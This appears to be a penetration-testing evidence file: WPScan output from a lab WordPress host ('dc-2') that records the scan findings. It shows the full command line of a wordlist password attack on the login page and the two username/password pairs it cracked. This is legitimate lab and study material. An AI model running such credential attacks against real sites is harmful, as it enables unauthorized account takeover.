@@ -1,0 +1,80 @@
+[+] URL: http://dc-2/ [10.0.2.8]
+[+] Started: Mon Nov 30 10:15:36 2026
+[+] Command Line: wpscan --url http://dc-2/ --usernames jerry,tom --passwords /home/shrdx/Documents/10.0.2.8/evidence/cewl_raw.txt --password-attack wp-login --max-threads 4 --request-timeout 20 --no-banner
+[+] Hostname: kali
+
+Interesting Finding(s):
+
+[+] Headers
+ | Interesting Entry: Server: Apache/2.4.10 (Debian)
+ | Found By: Headers (Passive Detection)
+ | Confidence: 100%
+
+[+] XML-RPC seems to be enabled: http://dc-2/xmlrpc.php
+ | Found By: Direct Access (Aggressive Detection)
+ | Confidence: 100%
+ | References:
+ |  - http://codex.wordpress.org/XML-RPC_Pingback_API
+ |  - https://www.rapid7.com/db/modules/auxiliary/scanner/http/wordpress_ghost_scanner/
+ |  - https://www.rapid7.com/db/modules/auxiliary/dos/http/wordpress_xmlrpc_dos/
+ |  - https://www.rapid7.com/db/modules/auxiliary/scanner/http/wordpress_xmlrpc_login/
+ |  - https://www.rapid7.com/db/modules/auxiliary/scanner/http/wordpress_pingback_access/
+
+[+] WordPress readme found: http://dc-2/readme.html
+ | Found By: Direct Access (Aggressive Detection)
+ | Confidence: 100%
+
+[+] The external WP-Cron seems to be enabled: http://dc-2/wp-cron.php
+ | Found By: Direct Access (Aggressive Detection)
+ | Confidence: 60%
+ | References:
+ |  - https://www.iplocation.net/defend-wordpress-from-ddos
+ |  - https://github.com/wpscanteam/wpscan/issues/1299
+
+[+] WordPress version 4.7.10 identified (Insecure, released on 2018-04-03).
+ | Found By: Rss Generator (Passive Detection)
+ |  - http://dc-2/index.php/feed/, <generator>https://wordpress.org/?v=4.7.10</generator>
+ | Confirmed By: Rss Generator (Passive Detection)
+ |  - http://dc-2/index.php/comments/feed/, <generator>https://wordpress.org/?v=4.7.10</generator>
+
+[+] WordPress theme in use: twentyseventeen
+ | Location: http://dc-2/wp-content/themes/twentyseventeen/
+ | Last Updated: 2026-08-18 6:30pm GMT (3 months ago, per WordPress.org)
+ | Active Installs: 300,000 (per WordPress.org)
+ | Readme: http://dc-2/wp-content/themes/twentyseventeen/README.txt
+ | [!] The version is out of date, the latest version is 4.1
+ | Style URL: http://dc-2/wp-content/themes/twentyseventeen/style.css?ver=4.7.10
+ | Style Name: Twenty Seventeen
+ | Style URI: https://wordpress.org/themes/twentyseventeen/
+ | Description: Twenty Seventeen brings your site to life with header video and immersive featured images. With a fo...
+ | Author: the WordPress team
+ | Author URI: https://wordpress.org/
+ |
+ | Found By: Css Style In Homepage (Passive Detection)
+ |
+ | Version: 1.2 (80% confidence)
+ | Found By: Style (Passive Detection)
+ |  - http://dc-2/wp-content/themes/twentyseventeen/style.css?ver=4.7.10, Match: 'Version: 1.2'
+
+[+] Performing password attack on Wp Login against 2 user/s
+
+Progress: |================================================================
+[SUCCESS] - jerry / adipiscing
+Progress: |===================================================================
+[SUCCESS] - tom / parturient
+Progress: |====================================================================|
+
+[!] Valid Combinations Found:
+ | Username: jerry, Password: adipiscing
+ | Username: tom, Password: parturient
+
+[!] No WPScan API Token given, as a result vulnerability data has not been output.
+[!] You can get a free API token with 25 daily requests by registering at https://wpscan.com/register
+[+] Finished: Mon Nov 30 10:16:00 2026
+[+] Requests Done: 482
+[+] Cached Requests: 5
+[+] Most response codes received: 200: 463, 404: 14, 302: 3, 500: 2
+[+] Data Sent: 126.874 KB
+[+] Data Received: 1.782 MB
+[+] Memory used: 229.648 MB
+[+] Elapsed time: 00:00:23
